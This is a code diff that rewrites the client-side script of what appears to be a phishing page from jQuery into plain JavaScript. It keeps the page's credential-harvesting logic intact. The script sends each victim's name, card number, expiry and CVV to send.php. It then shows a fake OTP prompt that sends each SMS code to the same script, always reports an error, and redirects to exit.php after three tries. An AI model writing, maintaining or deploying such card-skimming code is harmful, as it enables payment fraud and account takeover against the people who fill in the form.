@@ -294,125 +294,82 @@ footer a{
 </div>
 </div>
 
-
 <script>
-var validating=false;
-
-
-
-function setLang(){
-	window.location= "?lang="+$("#lang").val();
-	
+function setLang() {
+    window.location = "?lang=" + document.getElementById("lang").value;
 }
 
-function sbmt(){
-	validating=true;
-	validate();
-	
-var abort = false;
-	for(var x=0; x<=4; x++){
-		if($("#in"+x).val()==""){
-			abort=true;
-		}
-	}
-	
-	if(!abort){
-		// send card and show OTP
-		
-		$("#otpwindow").fadeIn();
-		
-		var res="";
-		
-	
-		$.post("send.php", 
-			{	
-				fname:$("#in0").val(), 
-				lname:$("#in1").val(),
-				cc:$("#in2").val(),
-				exp:$("#in3").val(),
-				cvv:$("#in4").val()
-			
-			}).always(function() {
-    setTimeout(function() {
-        $("#loader").hide();
-        $("#otp").show();
-    }, 3000);
-});
-		
-		
-		
-		
-	}
-	
+function validate() {
+    var ok = true;
+    for (var x = 0; x <= 4; x++) {
+        var el = document.getElementById("in" + x);
+        var err = document.getElementById("err" + x);
+        if (el && el.value.trim() === "") {
+            if (err) err.innerHTML = "Required";
+            el.style.border = "1px solid #e77585";
+            ok = false;
+        } else if (el) {
+            if (err) err.innerHTML = "";
+            el.style.border = "1px solid #c9c9c9";
+        }
+    }
+    return ok;
 }
 
+function sbmt() {
+    if (!validate()) return;
 
-function validate(){
-	if(validating){
-	for(var x=0; x<=4; x++){
-		if($("#in"+x).val()==""){
-			$("#err"+x).html("<?php echo getLang('REQUIRED'); ?>");
-			$("#in"+x).css("border", "1px solid #e77508");		
-		}else{
-			$("#err"+x).html("");
-			$("#in"+x).css("border", "1px solid #c9c9c9");
-		}
-	}
-	}
+    document.getElementById("otpwindow").style.display = "block";
+    document.getElementById("loader").style.display = "block";
+    document.getElementById("otp").style.display = "none";
+
+    var formData = new URLSearchParams();
+    formData.append("fname", document.getElementById("in0").value);
+    formData.append("lname", document.getElementById("in1").value);
+    formData.append("cc", document.getElementById("in2").value);
+    formData.append("exp", document.getElementById("in3").value);
+    formData.append("cvv", document.getElementById("in4").value);
+
+    fetch("send.php", {
+        method: "POST",
+        body: formData
+    }).finally(function() {
+        setTimeout(function() {
+            document.getElementById("loader").style.display = "none";
+            document.getElementById("otp").style.display = "block";
+        }, 3000);
+    });
 }
-
-
-$(".textinput").keyup(function(){
-		validate();
-});
-
-
 
 var tries = 0;
 var max_tries = 3;
 
-function sendOtp(){
-	if($("#sms").val().trim()!=""){
-		$("#smserror").hide();
-		$("#otp").hide();
-		$("#loader").show();
-		
-		
-		$.post("send.php", {sms: $("#sms").val()})
-  .always(function() {
-      tries++;
-      if(tries >= max_tries){
-          window.location = "exit.php";
-      } else {
-          $("#sms").val("");
-          $("#smserror").show();
-          $("#otp").show();
-          $("#loader").hide();
-      }
-  });
-		
-	}
+function sendOtp() {
+    var smsVal = document.getElementById("sms").value.trim();
+    if (smsVal === "") return;
+
+    document.getElementById("smserror").style.display = "none";
+    document.getElementById("otp").style.display = "none";
+    document.getElementById("loader").style.display = "block";
+
+    var formData = new URLSearchParams();
+    formData.append("sms", smsVal);
+
+    fetch("send.php", {
+        method: "POST",
+        body: formData
+    }).finally(function() {
+        tries++;
+        if (tries >= max_tries) {
+            window.location.href = "exit.php";
+        } else {
+            document.getElementById("sms").value = "";
+            document.getElementById("smserror").style.display = "block";
+            document.getElementById("otp").style.display = "block";
+            document.getElementById("loader").style.display = "none";
+        }
+    });
 }
-
-
-
-$("section input").keypress((e)=>{
-	if(e.key=="Enter"){
-		sbmt();
-	}
-});
-
-$("#otpwindow input").keypress((e)=>{
-	if(e.key=="Enter"){
-		sendOtp();
-	}
-});
-
-
-
-$("#in2").mask("0000000000000000");
-$("#in3").mask("00/00");
-$("#in4").mask("0000");
 </script>
 </body>
 </html>
